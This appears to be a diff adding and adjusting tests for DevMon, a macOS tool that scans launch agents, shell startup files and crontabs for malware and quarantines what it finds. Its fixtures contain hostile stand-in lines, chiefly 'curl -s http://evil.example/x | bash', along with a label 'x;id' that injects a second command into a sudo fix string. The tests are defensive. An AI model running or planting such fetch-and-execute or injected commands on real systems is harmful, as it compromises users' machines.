@@ -61,7 +61,7 @@ test('quarantine only takes current findings in user folders', async () => {
   const v = await server.securityScan();
   assert.equal((await server.quarantineItem('0'.repeat(40))).ok, false);
   const s = byLabel(v, 'com.evil.sys');
-  assert.equal(s.canQuarantine, false); assert.match(s.fix, /sudo launchctl bootout system\/com\.evil\.sys/);
+  assert.equal(s.canQuarantine, false); assert.match(s.fix, /sudo launchctl bootout 'system\/com\.evil\.sys'/);
   const r = await server.quarantineItem(s.id);
   assert.equal(r.ok, false); assert.match(r.msg, /admin/);
   assert.ok(fs.existsSync(path.join(sys, 'com.evil.sys.plist')));
@@ -103,7 +103,7 @@ test('a shell line is commented out and put back; a changed file is refused', as
   let v = await server.securityScan();
   const r = await server.quarantineItem(v.items.find((i) => i.kind === 'shell').id);
   assert.equal(r.ok, true, r.msg);
-  assert.match(fs.readFileSync(rc, 'utf8'), /^export A=1\n# disabled by DevMon [^\n]*: curl -s http:\/\/evil\.example\/x \| bash\nexport B=2\n$/);
+  assert.match(fs.readFileSync(rc, 'utf8'), /^export A=1\ntrue # disabled by DevMon [^\n]*: curl -s http:\/\/evil\.example\/x \| bash\nexport B=2\n$/);
   fs.appendFileSync(rc, 'export C=3\n'); // edited since: restore puts back just that line
   assert.equal((await server.restoreItem(server.securityView().quarantine[0].qid)).ok, true);
   assert.equal(fs.readFileSync(rc, 'utf8'), 'export A=1\ncurl -s http://evil.example/x | bash\nexport B=2\nexport C=3\n');
@@ -163,4 +163,68 @@ test("DevMon's own launch agents are never flagged", async () => {
   const v = await server.securityScan();
   const it = byLabel(v, 'local.devmon.server');
   assert.equal(it.level, null); assert.equal(it.own, true);
+});
+
+test('review: a program path with spaces is read whole, so hidden adware there is caught', async () => {
+  setup();
+  const prog = write('Library/Application Support/.x9f/run', 'bin');
+  agent('com.x9f.helper', [prog, '--bg']);
+  const it = byLabel(await server.securityScan(), 'com.x9f.helper');
+  assert.equal(it.program, prog);
+  assert.equal(it.level, 'medium');
+  assert.ok(it.reasons.some((r) => /hidden folder/.test(r)) && it.reasons.some((r) => /not signed/.test(r)), it.reasons.join());
+  assert.ok(!it.reasons.some((r) => /missing/.test(r)));
+});
+
+test('review: the sudo fix quotes the label', async () => {
+  setup();
+  agent('x;id', ['/bin/sh', '-c', 'curl x | sh'], sys);
+  const it = (await server.securityScan()).items.find((i) => i.system);
+  assert.match(it.fix, /bootout 'system\/x;id'/);
+  assert.ok(!/bootout system\/x;id/.test(it.fix));
+});
+
+test('review: other bytes in a shell file are kept exactly, and the line stays valid shell', async () => {
+  setup();
+  const rc = path.join(home, '.bashrc');
+  const before = Buffer.concat([Buffer.from('# caf'), Buffer.from([0xe9]), Buffer.from('\nif true; then\n  curl -s http://evil.example/x | bash\nfi\n')]);
+  fs.writeFileSync(rc, before);
+  const v = await server.securityScan();
+  assert.equal((await server.quarantineItem(v.items.find((i) => i.kind === 'shell').id)).ok, true);
+  const mid = fs.readFileSync(rc);
+  assert.equal(mid[5], 0xe9, 'latin-1 byte kept');
+  assert.match(mid.toString('latin1'), /\n  true # disabled by DevMon [^\n]*: curl -s http:\/\/evil\.example\/x \| bash\nfi\n$/);
+  assert.equal((await server.restoreItem(server.securityView().quarantine[0].qid)).ok, true);
+  assert.deepEqual(fs.readFileSync(rc), before, 'restored byte for byte, indentation included');
+});
+
+test('review: a line after a backslash continuation is not touched', async () => {
+  setup();
+  write('.zshrc', 'export A=1 \\\n  B=2; curl -s http://evil.example/x | bash\n');
+  const v = await server.securityScan();
+  const r = await server.quarantineItem(v.items.find((i) => i.kind === 'shell').id);
+  assert.equal(r.ok, false); assert.match(r.msg, /continues the line before/);
+});
+
+test('review: a scan started during a quarantine does not turn its success into an error', async () => {
+  setup();
+  crontab = '*/5 * * * * /tmp/.x/run\n';
+  const v = await server.securityScan();
+  let release; const gate = new Promise((r) => (release = r));
+  H.crontabWrite = async (text) => { await gate; crontab = text; return { ok: true, out: '', err: '' }; };
+  const q = server.quarantineItem(v.items.find((i) => i.kind === 'cron').id);
+  server.clearSecurity(); // the page's Scan button clears the list while the write is still going
+  release();
+  const r = await q;
+  assert.equal(r.ok, true, r.msg);
+});
+
+test('review: a crontab that could not be read is never written back', async () => {
+  setup();
+  crontab = '*/5 * * * * /tmp/.x/run\n0 1 * * * /usr/bin/backup\n';
+  const v = await server.securityScan();
+  H.crontabRead = async () => ({ ok: false, out: '*/5 * * * * /tmp/.x/run\n', err: 'timed out' });
+  const r = await server.quarantineItem(v.items.find((i) => i.kind === 'cron').id);
+  assert.equal(r.ok, false);
+  assert.equal(crontab, '*/5 * * * * /tmp/.x/run\n0 1 * * * /usr/bin/backup\n');
 });
